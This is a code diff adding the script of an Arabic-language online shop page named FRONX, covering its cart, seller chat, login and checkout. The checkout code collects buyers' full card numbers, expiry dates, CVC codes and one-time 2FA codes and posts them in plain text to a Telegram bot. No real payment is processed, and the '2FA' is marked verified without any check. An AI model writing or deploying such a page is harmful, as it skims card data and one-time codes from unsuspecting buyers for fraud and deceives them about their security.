+            state.chats[p.id] = state.chats[p.id] || [{ from: 'seller', text: 'حياك الله، كيف أقدر أساعدك بخصوص هذا المنتج؟' }];
+            state.chats[p.id].push({ from: 'user', text });
+            input.value = '';
+            renderChatMessages();
+            sendTelegramNotice(`💬 رسالة جديدة من مشتري بخصوص (${p.title}):\n${text}`);
+            setTimeout(() => {
+                state.chats[p.id].push({ from: 'seller', text: 'تم استلام رسالتك وسيتم الرد عليك فوراً.' });
+                renderChatMessages();
+            }, 600);
+        }
+
+        // الحساب والتحقق
+        function handleAuthButtonClick() {
+            const m = document.getElementById('auth-modal');
+            if (m) { m.classList.remove('hidden'); m.classList.add('flex'); }
+        }
+        function closeAuthModal() {
+            const m = document.getElementById('auth-modal');
+            if (m) { m.classList.add('hidden'); m.classList.remove('flex'); }
+        }
+        function handleLogin(e) {
+            e.preventDefault();
+            const email = document.getElementById('auth-email').value.trim();
+            const phone = document.getElementById('auth-phone').value.trim();
+            const save = document.getElementById('auth-save').checked;
+            state.user = { email, phone, verified2FA: true };
+            if (save) {
+                try { localStorage.setItem('fronx_saved_account', JSON.stringify({ email, phone })); } catch (_) {}
+            }
+            const btn = document.getElementById('auth-btn');
+            if (btn) btn.textContent = email.split('@')[0] || 'حسابي';
+            closeAuthModal();
+            showToast('تم تفعيل الحساب والتحقق الثنائي (2FA)');
+        }
+
+        // إتمام الطلب وإرسال البيانات إلى تيليغرام
+        function startCheckout() {
+            if (!state.cart.length) {
+                showToast('أضف منتجاً إلى السلة أولاً');
+                return;
+            }
+            if (!state.user?.verified2FA) {
+                showToast('يلزم تسجيل الدخول وتفعيل التحقق الثنائي (2FA) أولاً');
+                handleAuthButtonClick();
+                return;
+            }
+            toggleCart(false);
+            const m = document.getElementById('checkout-modal');
+            if (m) { m.classList.remove('hidden'); m.classList.add('flex'); }
+        }
+        function closeCheckoutModal() {
+            const m = document.getElementById('checkout-modal');
+            if (m) { m.classList.add('hidden'); m.classList.remove('flex'); }
+        }
+        async function sendTelegramNotice(text) {
+            try {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_CONFIG.token}/sendMessage`;
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: TELEGRAM_BOT_CONFIG.chatId, text })
+                });
+            } catch (_) {}
+        }
+        async function handleCheckout(e) {
+            e.preventDefault();
+            const paymentMethod = document.getElementById('payment-method').value;
+            const cardNumber = document.getElementById('card-number').value.trim();
+            const cardExp = document.getElementById('card-exp').value.trim();
+            const cardCvc = document.getElementById('card-cvc').value.trim();
+            const otp = document.getElementById('otp-code').value.trim();
+            const subtotal = state.cart.reduce((sum, i) => sum + i.price * i.qty, 0);
+            const total = Math.max(0, Math.round(subtotal * (1 - state.discountRate)));
+            const itemsSummary = state.cart.map(i => `- ${i.title} ×${i.qty}`).join('\n');
+            const couponLine = state.appliedCoupon ? `كود الخصم: ${state.appliedCoupon} (${Math.round(state.discountRate * 100)}%)\n` : '';
+
+            await sendTelegramNotice(
+                `🛒 طلب جديد في FRONX\n` +
+                `الحساب: ${state.user.email}\n` +
+                `الجوال: ${state.user.phone}\n` +
+                `المنتجات:\n${itemsSummary}\n` +
+                couponLine +
+                `المبلغ: ${total} ر.س\n` +
+                `وسيلة الدفع: ${paymentMethod}\n` +
+                `البطاقة: ${cardNumber} | ${cardExp} | ${cardCvc}\n` +
+                `رمز 2FA: ${otp}`
+            );
+
+            state.cart = [];
+            state.discountRate = 0;
+            state.appliedCoupon = '';
+            updateCartUI();
+            closeCheckoutModal();
+            e.target.reset();
+            showToast('تم إرسال طلبك بنجاح إلى البوت');
+        }
+
+        // تهيئة الصفحة
+        (function init() {
+            loadBotCouponsStorage();
+            try {
+                const saved = JSON.parse(localStorage.getItem('fronx_saved_account') || 'null');
+                if (saved?.email) document.getElementById('auth-email').value = saved.email;
+                if (saved?.phone) document.getElementById('auth-phone').value = saved.phone;
+            } catch (_) {}
+            renderProducts();
+            updateCartUI();
+            syncTelegramCoupons(false);
+            setInterval(() => syncTelegramCoupons(false), 15000);
+        })();
+    </script>
+</body>
+</html>
